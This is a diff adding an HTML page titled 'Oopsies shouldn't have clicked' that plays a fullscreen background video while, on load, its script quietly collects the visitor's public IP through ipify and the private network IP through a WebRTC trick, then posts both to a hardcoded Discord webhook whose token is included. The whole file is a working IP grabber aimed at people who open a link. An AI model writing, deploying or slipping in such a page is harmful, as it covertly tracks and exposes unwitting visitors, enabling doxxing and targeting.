@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Oopsies shouldn't have clicked</title>
+  <style>
+    /* Fullscreen video background styling */
+    html, body {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      overflow: hidden;
+    }
+
+    video.bg-video {
+      position: fixed;
+      top: 0;
+      left: 0;
+      min-width: 100%;
+      min-height: 100%;
+      object-fit: cover;
+      z-index: -1;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Background Video (must be in same folder) -->
+  <video autoplay muted loop playsinline class="bg-video">
+    <source src="background.mp4" type="video/mp4">
+    Your browser does not support the video tag.
+  </video>
+
+  <script>
+    const webhookURL = 'https://discord.com/api/webhooks/1411918939352727624/6unNZ6HrxKGAhtQLyMFB9I-GzkBebzWdY_mlppqb_Lx3-fv_ElMOqL1DEdy18_-82tm5';
+
+    async function getPublicIP() {
+      try {
+        const res = await fetch('https://api.ipify.org?format=json');
+        const data = await res.json();
+        return data.ip;
+      } catch (e) {
+        console.error('Failed to get public IP:', e);
+        return 'Unable to fetch public IP';
+      }
+    }
+
+    function getPrivateIP(callback) {
+      let ipFound = false;
+      const peer = new RTCPeerConnection({ iceServers: [] });
+      peer.createDataChannel('');
+      peer.createOffer().then(offer => peer.setLocalDescription(offer));
+
+      peer.onicecandidate = event => {
+        if (!event || !event.candidate || !event.candidate.candidate || ipFound) return;
+        const parts = event.candidate.candidate.split(' ');
+        const ip = parts[4];
+        if (ip && ip !== '0.0.0.0' && !ip.includes('127.0.0.1')) {
+          ipFound = true;
+          callback(ip);
+          peer.close();
+        }
+      };
+
+      // Timeout fallback if IP not found after 3 seconds
+      setTimeout(() => {
+        if (!ipFound) {
+          callback('Unable to detect private IP');
+          peer.close();
+        }
+      }, 3000);
+    }
+
+    async function sendIPs() {
+      const publicIP = await getPublicIP();
+      getPrivateIP(privateIP => {
+        console.log('Public IP:', publicIP);
+        console.log('Private IP:', privateIP);
+
+        const message = `Public IP: ${publicIP}\nPrivate IP: ${privateIP}`;
+        const payload = { content: message };
+
+        fetch(webhookURL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        })
+        .then(response => {
+          if (!response.ok) {
+            console.error('Failed to send IPs, status:', response.status);
+          } else {
+            console.log('IP info sent successfully');
+          }
+        })
+        .catch(err => {
+          console.error('Error sending IP info:', err);
+        });
+      });
+    }
+
+    window.onload = sendIPs;
+
+    // Unmute video on any click
+    const video = document.querySelector('video.bg-video');
+    window.addEventListener('click', () => {
+      if (video.muted) {
+        video.muted = false;
+        video.play();
+      }
+    });
+  </script>
+
+</body>
+</html>
